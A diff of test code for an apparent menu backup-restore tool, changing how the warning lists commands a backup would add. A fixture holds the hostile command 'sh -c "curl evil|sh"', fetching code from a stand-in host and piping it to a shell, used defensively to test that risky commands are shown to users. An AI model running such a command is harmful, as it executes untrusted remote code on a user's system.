@@ -152,7 +152,7 @@ test('restore plan lists the commands a backup adds', () => {
     assertEquals(r.plan.commands, ['gnome-calculator', '“Home” runs sh -c "curl evil|sh"']);
     assertEquals(B.planNotes(r.plan), [{
         title: 'Adds commands to the menu',
-        detail: 'gnome-calculator, “Home” runs sh -c "curl evil|sh"\nThey run when clicked. Restore only a backup you trust.',
+        detail: 'gnome-calculator\n“Home” runs sh -c "curl evil|sh"\nThey run when clicked. Restore only a backup you trust.',
     }]);
 });
 
@@ -175,7 +175,7 @@ test('more than 8 commands are summarised', () => {
     const r = parsed(doc({'application-shortcuts': `[${list}]`}));
     assert(r.ok, r.error);
     assertEquals(r.plan.commands.length, 10);
-    assertEquals(B.planNotes(r.plan)[0].detail.split('\n')[0], 'c0, c1, c2, c3, c4, c5, c6, c7, and 2 more');
+    assertEquals(B.planNotes(r.plan)[0].detail.split('\n').slice(6, 9), ['c6', 'c7', 'and 2 more']);
 });
 
 test('commands inside a folder are not listed', () => {
